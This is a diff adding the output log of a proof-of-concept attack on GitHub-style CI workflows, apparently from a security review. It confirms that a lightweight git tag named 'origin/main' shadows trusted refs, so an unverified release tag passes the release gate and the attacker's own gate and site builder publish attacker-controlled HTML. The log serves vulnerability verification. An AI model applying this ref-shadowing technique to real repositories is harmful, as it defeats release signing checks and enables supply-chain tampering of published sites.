@@ -1,0 +1,15 @@
+CONTROL release.yml gate (no shadow ref): exit=1 :: ERROR: Non-draft tag v1.0.0-rc1 requires /tmp/claude-1001/s/511564478008/scratchpad/R/poc-shadow/h/wf/shadow/runner-control/conformance/independent-verification.json proving independent Go + Rust clea
+origin refs after attack:
+  refs/heads/main 8b06d54
+  refs/tags/origin/main a39f9d6
+  refs/tags/v1.0.0-rc1 1936346
+ATTACK release.yml stage (lines 26-32): exit=0 :: warning: refname 'origin/main' is ambiguous.
+ATTACK release.yml verify (lines 39-90): exit=0 :: HEAD is now at 8b06d54 release v1.0.0-rc1 WITHOUT conformance/independent-verification.json
+ATTACK release.yml gate (lines 104-152): exit=0 :: warning: refname 'origin/main' is ambiguous.
+  git ambiguity warning printed: True; staged trusted gate is attacker code: True; marker: True
+ATTACK deploy-site.yml stage (lines 50-56): exit=0 :: warning: refname 'origin/main' is ambiguous.
+ATTACK deploy-site.yml resolve (lines 64-134): exit=0 :: HEAD is now at 8b06d54 release v1.0.0-rc1 WITHOUT conformance/independent-verification.json
+ATTACK deploy-site.yml gate (lines 148-193): exit=0 :: warning: refname 'origin/main' is ambiguous.
+ATTACK deploy-site.yml build (lines 216-226): exit=0 :: attacker build_site.py wrote site/index.html
+  deploy-site: shadow gate marker=True shadow build_site marker=True site/index.html='<h1>attacker-controlled seallink.org</h1>'
+RESULT: CONFIRMED -- a lightweight tag named `origin/main` replaces the workflows' trusted tools, ALLOWED_SIGNERS and implementer-signers: the release.yml rc1_gate passes a tag the honest gate refuses, and deploy-site.yml runs the attacker's gate and site builder (output = the artifact the production deploy job publishes)
